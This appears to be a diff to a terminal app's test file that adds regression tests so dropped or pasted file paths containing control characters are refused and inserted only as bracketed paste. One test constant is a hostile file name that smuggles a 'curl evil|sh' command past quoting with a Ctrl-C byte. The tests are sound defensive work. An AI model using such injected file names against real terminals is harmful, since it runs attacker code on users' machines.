@@ -77,7 +77,7 @@ test('TerminalPanel uploads file drops through the selected-server client', () =
   assert.match(panel, /upload:[\s\S]{0,200}?terminalClientContext\.client\.uploadDroppedFiles\(/u)
   assert.match(panel, /await uploadTerminalDropFiles\(\s*files,\s*upload,/u)
   assert.match(panel, /const handleDrop = async[\s\S]*shouldInterceptTerminalDrop[\s\S]*event\.preventDefault\(\)/u)
-  assert.match(panel, /getTerminalDropText\(\s*dataTransfer,\s*route\.resolveNativePath,/u)
+  assert.match(panel, /readTerminalDrop\(\s*dataTransfer,\s*route\.resolveNativePath,/u)
 })
 
 test('a file URL becomes its path', () => {
@@ -114,4 +114,46 @@ test('a paste supplies a path only for a copied file or a file URL', () => {
   assert.deepEqual(getPastedPath(drop({ files: [file], values: { 'text/plain': 'file:///Users/sam/report.pdf' } })), { kind: 'path', path: '/Users/sam/report.pdf' })
   // A plain path pastes as ordinary text, so the field is left to handle it.
   assert.equal(getPastedPath(drop({ values: { 'text/plain': '/Users/sam/notes.md' } })), null)
+})
+
+// #1015: a file name holding C0/DEL control characters must never reach the
+// PTY. `quoteTerminalPath` only escapes quotes, so `a<ETX>curl evil|sh<CR>`
+// would end the quoting at Ctrl-C and run the rest.
+const HOSTILE_PATH = '/repo/a\u0003curl evil|sh\r'
+
+test('a dropped path holding control characters is refused, not quoted', () => {
+  const quoted = getTerminalDropText(
+    drop({ types: ['terminay/path'], values: { 'terminay/path': HOSTILE_PATH } }),
+  )
+  assert.equal(quoted, null, `control bytes reached the terminal: ${JSON.stringify(quoted)}`)
+
+  const fromText = getTerminalDropText(
+    drop({ types: ['text/plain'], values: { 'text/plain': `/repo/a\u007fb` } }),
+  )
+  assert.equal(fromText, null, `control bytes reached the terminal: ${JSON.stringify(fromText)}`)
+
+  const native = getTerminalDropText(
+    drop({ types: ['Files'], files: [{ name: 'ok' }, { name: 'bad' }] }),
+    file => (file.name === 'ok' ? '/repo/ok' : '/repo/a\nb'),
+  )
+  assert.equal(native, null, `control bytes reached the terminal: ${JSON.stringify(native)}`)
+  // Refused, a path drop is still claimed so the browser never opens it.
+  assert.equal(
+    shouldInterceptTerminalDrop(drop({ types: ['terminay/path'], values: { 'terminay/path': HOSTILE_PATH } })),
+    true,
+  )
+})
+
+test('every terminal drop is inserted as a bracketed paste, never as raw input', () => {
+  const handler = name => {
+    const start = panel.indexOf(`const ${name} = `)
+    assert.notEqual(start, -1, `${name} not found`)
+    const end = panel.indexOf('\n\t\t};\n', start)
+    return panel.slice(start, end)
+  }
+  for (const name of ['handleExplorerPathDrop', 'handleDrop']) {
+    const body = handler(name)
+    assert.doesNotMatch(body, /writePanelInput\(/u, `${name} writes the dropped path raw to the PTY`)
+    assert.match(body, /pasteTerminalText\(/u, `${name} does not paste through terminal.paste`)
+  }
 })
